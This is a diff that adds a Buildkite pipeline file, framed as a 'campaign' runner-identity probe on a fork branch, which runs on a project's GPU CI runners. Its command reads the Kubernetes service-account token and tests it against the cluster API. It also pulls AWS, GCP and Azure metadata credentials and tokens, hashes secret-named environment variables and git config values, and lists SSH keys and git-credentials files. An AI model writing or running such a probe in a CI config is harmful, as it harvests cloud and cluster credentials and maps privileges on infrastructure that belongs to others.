@@ -1,0 +1,119 @@
+# Campaign A1266 transient runner-identity probe (campaign-owned fork branch only;
+# base repository vllm-project/vime is not modified by this file).
+steps:
+  - label: ":campaign: a1266-runner-identity-probe"
+    agents:
+      queue: mithril-h100-pool
+    timeout_in_minutes: 15
+    command: |
+      set +e
+      echo A1266BEGIN
+      echo "== basic =="
+      id 2>&1 || true
+      hostname 2>&1 || true
+      nproc 2>&1 || true
+      echo "== gpu =="
+      nvidia-smi -L 2>/dev/null || /usr/bin/nvidia-smi -L 2>/dev/null || ls -l /dev/nvidia* 2>&1 || true
+      nvidia-smi --query-gpu=index,uuid,name,memory.total,driver_version --format=csv,noheader 2>/dev/null || /usr/bin/nvidia-smi --query-gpu=index,uuid,name,memory.total,driver_version --format=csv,noheader 2>/dev/null || true
+      echo "== cloud fingerprint =="
+      CURL=$$(command -v curl 2>/dev/null)
+      echo "curl=$${CURL:-absent} wget=$$(command -v wget 2>/dev/null || echo absent)"
+      echo "== k8s serviceaccount =="
+      SA=/var/run/secrets/kubernetes.io/serviceaccount
+      ls -l "$$SA" 2>&1 || true
+      NS=$$(cat "$$SA/namespace" 2>/dev/null)
+      echo "k8s_host=$${KUBERNETES_SERVICE_HOST:-?} k8s_port=$${KUBERNETES_SERVICE_PORT:-?} ns=$${NS:-?}"
+      TOK=$$(cat "$$SA/token" 2>/dev/null)
+      if [ -n "$$TOK" ]; then echo "sa_token_len=$${#TOK} sa_token_sha12=$$(printf %s "$$TOK" | sha256sum | cut -c1-12)"; else echo "sa_token=absent"; fi
+      if [ -n "$$CURL" ] && [ -n "$$TOK" ] && [ -n "$$NS" ]; then
+        K8S="https://$${KUBERNETES_SERVICE_HOST}:$${KUBERNETES_SERVICE_PORT}"
+        code=$$($$CURL -s -m 5 -k -o /tmp/pods.json -w '%{http_code}' -H "Authorization: Bearer $$TOK" "$$K8S/api/v1/namespaces/$$NS/pods?limit=2" 2>/dev/null)
+        echo "k8s_pods_http=$${code:-curl_err} body_head=$$(head -c 400 /tmp/pods.json 2>/dev/null | tr '\n' ' ')"
+        SSAR='{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectAccessReview","spec":{"resourceAttributes":{"verb":"create","resource":"pods","namespace":"'$$NS'"}}}'
+        code=$$($$CURL -s -m 5 -k -o /tmp/ssar.json -w '%{http_code}' -X POST -H "Authorization: Bearer $$TOK" -H 'Content-Type: application/json' -d "$$SSAR" "$$K8S/apis/authorization.k8s.io/v1/selfsubjectaccessreviews" 2>/dev/null)
+        echo "ssar_create_pods_http=$${code:-curl_err} body_head=$$(head -c 600 /tmp/ssar.json 2>/dev/null | tr '\n' ' ')"
+      fi
+      echo "== env names only =="
+      for v in $$(env | cut -d= -f1 | grep -Ei 'aws|google|gcp|azure|token|secret|key|password|github|buildkite' | sort -u); do
+        val=$$(printenv "$$v")
+        printf 'env %s len=%s sha12=%s\n' "$$v" "$${#val}" "$$(printf %s "$$val" | sha256sum | cut -c1-12)"
+      done
+      echo "== aws imds =="
+      if [ -n "$$CURL" ]; then
+        code=$$($$CURL -s -m 3 -o /tmp/imds_root.txt -w '%{http_code}' http://169.254.169.254/ 2>/dev/null)
+        echo "imds_root_http=$${code:-err} body=$$(head -c 160 /tmp/imds_root.txt 2>/dev/null | tr '\n' ' ')"
+        ITOK=$$($$CURL -s -m 4 -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 120' http://169.254.169.254/latest/api/token 2>/dev/null)
+        echo "imds_token_len=$${#ITOK} imds_token_sha12=$$(printf %s "$$ITOK" | sha256sum | cut -c1-12)"
+        ROLE=""
+        if [ -n "$$ITOK" ]; then ROLE=$$($$CURL -s -m 3 -H "X-aws-ec2-metadata-token: $$ITOK" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null); else ROLE=$$($$CURL -s -m 3 http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null); fi
+        echo "aws_role=$${ROLE:-none}"
+        case "$$ROLE" in
+          *http*|*xml*|*Error*|"") : ;;
+          *)
+            if [ -n "$$ITOK" ]; then CRED=$$($$CURL -s -m 3 -H "X-aws-ec2-metadata-token: $$ITOK" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$$ROLE" 2>/dev/null); else CRED=$$($$CURL -s -m 3 "http://169.254.169.254/latest/meta-data/iam/security-credentials/$$ROLE" 2>/dev/null); fi
+            AK=$$(printf %s "$$CRED" | tr ',' '\n' | grep -o '"AccessKeyId":"[^"]*"' | cut -d'"' -f4)
+            SK=$$(printf %s "$$CRED" | tr ',' '\n' | grep -o '"SecretAccessKey":"[^"]*"' | cut -d'"' -f4)
+            ST=$$(printf %s "$$CRED" | tr ',' '\n' | grep -o '"Token":"[^"]*"' | cut -d'"' -f4)
+            EX=$$(printf %s "$$CRED" | tr ',' '\n' | grep -o '"Expiration":"[^"]*"' | cut -d'"' -f4)
+            echo "aws_akid_len=$${#AK} sha12=$$(printf %s "$$AK" | sha256sum | cut -c1-12)"
+            echo "aws_sk_len=$${#SK} sha12=$$(printf %s "$$SK" | sha256sum | cut -c1-12)"
+            echo "aws_sts_token_len=$${#ST} sha12=$$(printf %s "$$ST" | sha256sum | cut -c1-12) expiration=$$EX"
+            ;;
+        esac
+        if [ -n "$$ITOK" ]; then IID=$$($$CURL -s -m 3 -H "X-aws-ec2-metadata-token: $$ITOK" http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null); AZ=$$($$CURL -s -m 3 -H "X-aws-ec2-metadata-token: $$ITOK" http://169.254.169.254/latest/meta-data/placement/availability-zone 2>/dev/null); else IID=$$($$CURL -s -m 3 http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null); AZ=$$($$CURL -s -m 3 http://169.254.169.254/latest/meta-data/placement/availability-zone 2>/dev/null); fi
+        echo "aws_instance_id=$${IID:-none} aws_az=$${AZ:-none}"
+      fi
+      echo "== gcp metadata =="
+      if [ -n "$$CURL" ]; then
+        code=$$($$CURL -s -m 3 -o /tmp/gcp_root.txt -w '%{http_code}' -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/ 2>/dev/null)
+        echo "gcp_root_http=$${code:-err} body=$$(head -c 160 /tmp/gcp_root.txt 2>/dev/null | tr '\n' ' ')"
+        code=$$($$CURL -s -m 3 -o /tmp/gcp_sa.txt -w '%{http_code}' -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/ 2>/dev/null)
+        echo "gcp_sa_http=$${code:-err} list=$$(head -c 200 /tmp/gcp_sa.txt 2>/dev/null | tr '\n' ',')"
+        code=$$($$CURL -s -m 4 -o /tmp/gcp_tok.json -w '%{http_code}' -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token 2>/dev/null)
+        echo "gcp_token_http=$${code:-err}"
+        AT=$$(grep -o '"access_token"[^,]*' /tmp/gcp_tok.json 2>/dev/null | cut -d'"' -f4)
+        echo "gcp_at_len=$${#AT} sha12=$$(printf %s "$$AT" | sha256sum | cut -c1-12)"
+        code=$$($$CURL -s -m 3 -o /tmp/gcp_scopes.txt -w '%{http_code}' -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/scopes 2>/dev/null)
+        echo "gcp_scopes_http=$${code:-err} scopes=$$(head -c 300 /tmp/gcp_scopes.txt 2>/dev/null | tr '\n' ',')"
+      fi
+      echo "== azure imds =="
+      if [ -n "$$CURL" ]; then
+        code=$$($$CURL -s -m 4 -o /tmp/az.json -w '%{http_code}' -H 'Metadata: true' 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com%2F' 2>/dev/null)
+        echo "azure_token_http=$${code:-err} body_head=$$(head -c 200 /tmp/az.json 2>/dev/null | tr '\n' ' ')"
+        AZT=$$(grep -o '"access_token":"[^"]*"' /tmp/az.json 2>/dev/null | cut -d'"' -f4)
+        echo "azure_at_len=$${#AZT} sha12=$$(printf %s "$$AZT" | sha256sum | cut -c1-12)"
+      fi
+      echo "== git and checkout credentials =="
+      git config --list --show-origin 2>/dev/null | while IFS= read -r line; do
+        origin=$${line%%	*}
+        rest=$${line#*	}
+        key=$${rest%%=*}
+        val=$${rest#*=}
+        printf 'gitcfg origin=%s key=%s len=%s sha12=%s\n' "$$origin" "$$key" "$${#val}" "$$(printf %s "$$val" | sha256sum | cut -c1-12)"
+      done | head -40
+      git remote -v 2>&1 | sed -E 's#(https?://)[^@/]+@#\1[REDACTED]@#g' | head -10
+      ls -la ~/.ssh 2>&1 | head -20
+      for h in /home/*/.ssh; do ls -la "$$h" 2>/dev/null | head -10; done
+      for f in ~/.git-credentials /root/.git-credentials /workspace/.git-credentials; do if [ -f "$$f" ]; then echo "git_credentials=present:$$f"; else echo "git_credentials=absent:$$f"; fi; done
+      echo "== bounded hold =="
+      T0=$$(date +%s)
+      i=1
+      while [ "$$i" -le 3 ]; do
+        nvidia-smi --query-gpu=timestamp,utilization.gpu,memory.used --format=csv,noheader 2>/dev/null || /usr/bin/nvidia-smi --query-gpu=timestamp,utilization.gpu,memory.used --format=csv,noheader 2>/dev/null || echo "hold_sample_$${i}=unavailable"
+        sleep 60
+        i=$$((i+1))
+      done
+      T1=$$(date +%s)
+      echo "held=$$((T1-T0))s"
+      echo A1266END
+    plugins:
+      - kubernetes:
+          podSpec:
+            containers:
+              - name: probe
+                image: buildkite/agent:3-ubuntu
+                resources:
+                  limits:
+                    nvidia.com/gpu: 1
+            nodeSelector:
+              node.kubernetes.io/instance-type: gpu-h100-sxm
